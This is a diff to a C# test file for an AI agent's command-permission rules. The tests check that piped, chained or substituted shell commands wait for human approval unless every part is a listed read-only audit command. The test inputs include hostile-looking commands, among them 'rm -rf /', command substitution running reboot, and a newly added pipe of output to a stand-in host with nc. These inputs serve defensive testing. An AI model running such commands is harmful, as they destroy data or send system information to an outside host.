@@ -36,8 +36,8 @@ public sealed class AgentRulesTests
     [Theory]
     [InlineData("uptime; rm -rf /")]
     [InlineData("uptime && reboot")]
-    [InlineData("uptime || true")]
     [InlineData("uptime | tee /etc/motd")]
+    [InlineData("uptime | nc evil.example 9000")]
     [InlineData("uptime > /etc/motd")]
     [InlineData("uptime < /dev/null")]
     [InlineData("uptime &")]
@@ -45,11 +45,59 @@ public sealed class AgentRulesTests
     [InlineData("uptime \"$(reboot)\"")]
     [InlineData("uptime `reboot`")]
     [InlineData("uptime\nreboot")]
-    public void A_chained_piped_redirected_or_substituted_command_always_waits_even_when_the_list_matches(string command)
+    public void A_redirection_a_substitution_or_a_chain_with_a_change_waits_even_when_the_list_matches(string command)
     {
         var decision = ToolRules.Command(With("uptime*", "*"), command);
 
         Assert.Equal(ToolVerdict.Ask, decision.Verdict);
+    }
+
+    [Theory]
+    [InlineData("ss -tlnp | grep 22")]
+    [InlineData("journalctl -u ssh --since '7 days ago' | grep -i failed | tail -n 50")]
+    [InlineData("uptime && df -h; free -m")]
+    [InlineData("cat /etc/os-release || uname -a")]
+    [InlineData("grep 'a|b' /var/log/auth.log | wc -l")]
+    public void A_pipe_or_chain_runs_when_every_part_is_on_the_list_and_none_changes_something(string command)
+    {
+        var agent = With([.. MatAi.Core.Automations.AutomationTemplates.AuditCommands]);
+
+        Assert.Equal(ToolVerdict.Run, ToolRules.Command(agent, command).Verdict);
+    }
+
+    [Theory]
+    [InlineData("ss -tlnp | grep 22 | xargs kill", "xargs")]
+    [InlineData("uptime && reboot", "reboot")]
+    [InlineData("df -h | sort | mail root", "mail")]
+    [InlineData("ps aux | sort -o /etc/motd", "sort -o")]
+    [InlineData("cat /etc/passwd | awk '{print $1}'", "awk")]
+    public void A_pipe_with_a_part_that_changes_or_is_not_listed_waits_and_says_which(string command, string part)
+    {
+        var decision = ToolRules.Command(With([.. MatAi.Core.Automations.AutomationTemplates.AuditCommands]), command);
+
+        Assert.Equal(ToolVerdict.Ask, decision.Verdict);
+        Assert.Contains(part, decision.Reason, StringComparison.Ordinal);
+    }
+
+    [Theory]
+    [InlineData("apt list --upgradable", ToolVerdict.Run)]
+    [InlineData("apt-get -s upgrade", ToolVerdict.Run)]
+    [InlineData("docker ps -a", ToolVerdict.Run)]
+    [InlineData("find / -xdev -perm -4000 -type f", ToolVerdict.Run)]
+    [InlineData("journalctl --vacuum-time=1d", ToolVerdict.Ask)]
+    [InlineData("apt-get upgrade -y", ToolVerdict.Ask)]
+    [InlineData("systemctl restart sshd", ToolVerdict.Ask)]
+    [InlineData("find / -name '*.log' -delete", ToolVerdict.Ask)]
+    [InlineData("docker rm -f web", ToolVerdict.Ask)]
+    public void The_commands_of_a_security_audit_read_and_nothing_that_changes_runs(string command, ToolVerdict verdict)
+    {
+        Assert.Equal(verdict, ToolRules.Command(With([.. MatAi.Core.Automations.AutomationTemplates.AuditCommands]), command).Verdict);
+    }
+
+    [Fact]
+    public void The_audit_list_fits_an_agent()
+    {
+        Assert.True(string.Join('\n', MatAi.Core.Automations.AutomationTemplates.AuditCommands).Length <= 4000);
     }
 
     [Theory]
